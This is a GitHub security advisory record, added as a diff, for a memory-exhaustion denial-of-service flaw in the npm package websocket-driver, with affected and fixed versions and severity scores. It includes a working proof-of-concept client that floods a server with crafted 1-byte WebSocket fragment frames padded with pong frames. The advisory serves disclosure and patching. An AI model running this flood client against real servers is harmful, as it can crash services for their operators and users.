@@ -1,0 +1,178 @@
+advisory_id: GHSA-j7r2-xppq-m353
+datasource_id: github_osv/GHSA-j7r2-xppq-m353
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-j7r2-xppq-m353/GHSA-j7r2-xppq-m353.json
+aliases:
+  - CVE-2026-140000
+summary: |
+  websocket-driver: Memory exhaustion triggered by small fragment frames holding long-lived references to TCP reads
+  ### Summary
+
+  With the default configuration options, an unauthenticated remote client is able to force the server to retain large `Buffer` objects in memory far longer than necessary, by sending it a series of small fragment frames embedded in larger chunks of TCP input. This can cause substantial memory inflation and lead to the server running out of memory and crashing.
+
+  ### Details
+
+  `websocket-driver` handles incoming TCP input via a `pipe()` call that feeds `Buffer` objects read from a TCP stream into the driver. A class named `StreamReader` stores the sequence of received buffers in an array and its `read(length)` method is used by the parser to consume arbitrary-sized chunks of the input stream.
+
+  If the requested `length` is smaller than the length of the first `Buffer` in the input queue, the `Buffer.slice()` method is used to take a reference to a slice of that `Buffer` without copying it. Since `slice()` takes a reference to the source `Buffer`, the source is not garbage collected until all slices taken from it are dropped.
+
+  A client can abuse this by embedding a 1-byte fragmented message frame in a larger chunk of TCP input, for example a long sequence of pong frames. The parser will take a 4-byte slice for the frame mask and a 1-byte slice for the frame payload, and these slices will internally reference the original TCP read input. Since the fragments are buffered indefinitely until either the message is completed or the total of the 1-byte fragments exceeds `maxLength`, the client can make the server keep live references to the original TCP inputs long after it needs them. This substantially inflates the amount of memory the server is using and may lead to it crashing.
+
+  As of version 0.8.1, the parser does compact the buffered message fragments once 1,000,000 fragments are received, so the client is able to make the server retain up to 1,000,000 TCP read inputs before this limit is reached. Before version 0.8.1, this compaction limit does not exist and the server will buffer fragments until their length totals `maxLength`.
+
+  ### Proof of concept
+
+  This server uses `websocket-driver` to handle incoming connections, and periodically logs the amount of array buffer memory it is using:
+
+  ```js
+  const net = require('net')
+  const websocket = require('websocket-driver')
+
+  const server = net.createServer((connection) => {
+    const driver = websocket.server()
+
+    driver.on('connect', () => {
+      if (websocket.isWebSocket(driver)) driver.start()
+    })
+
+    driver.on('close', () => connection.end())
+    connection.pipe(driver.io).pipe(connection)
+  })
+
+  server.listen(5107, '127.0.0.1')
+
+  setInterval(() => {
+    const MiB = Math.round(process.memoryUsage().arrayBuffers / 1048576)
+    console.log('ArrayBuffers (MiB): ' + MiB)
+  }, 1000)
+  ```
+
+  This client connects and then sends 64 KiB chunks of input that consist of a single 1-byte fragment frame, padded out with pong frames. It sends this data continuously and never sends a final frame of the fragmented message:
+
+  ```js
+  const { randomBytes } = require('crypto')
+  const net = require('net')
+
+  // masked frames, mask key 00 00 00 00
+  let firstFragment = Buffer.from([0x01, 0x81, 0, 0, 0, 0, 0x61]) // text, FIN = 0, 1 byte
+  let continuation = Buffer.from([0x00, 0x81, 0, 0, 0, 0, 0x61]) // FIN = 0, 1 byte
+
+  function pong () {
+    return Buffer.concat([Buffer.from([0x8a, 0xfd, 0, 0, 0, 0]), randomBytes(125)])
+  }
+
+  // 1 continuation fragment + 500 pongs = about one 64 KiB socket read
+  let unit = Buffer.concat([continuation, ...Array.from({ length: 500 }, pong)])
+
+  let socket = net.connect(5107, '127.0.0.1')
+  socket.on('error', () => {})
+
+  socket.write(
+    'GET / HTTP/1.1\r\n' +
+    'Host: 127.0.0.1\r\n' +
+    'Connection: Upgrade\r\n' +
+    'Upgrade: websocket\r\n' +
+    `Sec-WebSocket-Key: ${btoa('the sample nonce')}\r\n` +
+    'Sec-WebSocket-Version: 13\r\n' +
+    '\r\n'
+  )
+
+  socket.once('data', () => {
+    socket.write(firstFragment)
+    let flood = () => {
+      while (socket.write(unit)) {}
+      socket.once('drain', flood)
+    }
+    flood()
+  })
+  ```
+
+  When running both of these, the server's memory use is observed to increase indefinitely. After patching, it remains at a low stable level.
+
+  ### Impact
+
+  A server using `websocket-driver` can be forced to retain unneeded `Buffer` objects in memory indefinitely by an unauthenticated remote client, causing it to run out of memory and crash.
+impacted_packages:
+  - purl: pkg:npm/websocket-driver
+    affected_versions: vers:npm/<0.8.2
+    fixed_versions: vers:npm/0.8.2
+    affected_packages:
+      - pkg:npm/websocket-driver@0.1.0
+      - pkg:npm/websocket-driver@0.2.0
+      - pkg:npm/websocket-driver@0.2.1
+      - pkg:npm/websocket-driver@0.2.2
+      - pkg:npm/websocket-driver@0.3.0
+      - pkg:npm/websocket-driver@0.3.1
+      - pkg:npm/websocket-driver@0.3.2
+      - pkg:npm/websocket-driver@0.3.3
+      - pkg:npm/websocket-driver@0.3.4
+      - pkg:npm/websocket-driver@0.3.5
+      - pkg:npm/websocket-driver@0.3.6
+      - pkg:npm/websocket-driver@0.4.0
+      - pkg:npm/websocket-driver@0.5.0
+      - pkg:npm/websocket-driver@0.5.1
+      - pkg:npm/websocket-driver@0.5.2
+      - pkg:npm/websocket-driver@0.5.3
+      - pkg:npm/websocket-driver@0.5.4
+      - pkg:npm/websocket-driver@0.6.0
+      - pkg:npm/websocket-driver@0.6.1
+      - pkg:npm/websocket-driver@0.6.2
+      - pkg:npm/websocket-driver@0.6.3
+      - pkg:npm/websocket-driver@0.6.4
+      - pkg:npm/websocket-driver@0.6.5
+      - pkg:npm/websocket-driver@0.7.0
+      - pkg:npm/websocket-driver@0.7.1
+      - pkg:npm/websocket-driver@0.7.3
+      - pkg:npm/websocket-driver@0.7.4
+      - pkg:npm/websocket-driver@0.7.5
+      - pkg:npm/websocket-driver@0.8.0
+      - pkg:npm/websocket-driver@0.8.1
+    fixed_packages:
+      - pkg:npm/websocket-driver@0.8.2
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/faye/websocket-driver-node
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/faye/websocket-driver-node
+        commit: 93c3c5fc43e40726eaa3c25d13d200f0ec12cfed
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '7.5'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-j7r2-xppq-m353/GHSA-j7r2-xppq-m353.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-400
+  - CWE-770
+references:
+  - url: https://github.com/faye/websocket-driver-node
+    reference_type:
+    reference_id:
+  - url: https://github.com/faye/websocket-driver-node/commit/93c3c5fc43e40726eaa3c25d13d200f0ec12cfed
+    reference_type:
+    reference_id:
+  - url: https://github.com/faye/websocket-driver-node/security/advisories/GHSA-j7r2-xppq-m353
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-140000
+    reference_type:
+    reference_id: CVE-2026-140000
+exploits: []
+status: Published
+date_published: '2026-12-03 02:45:03+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.8'
+  risk_score: '3.4'
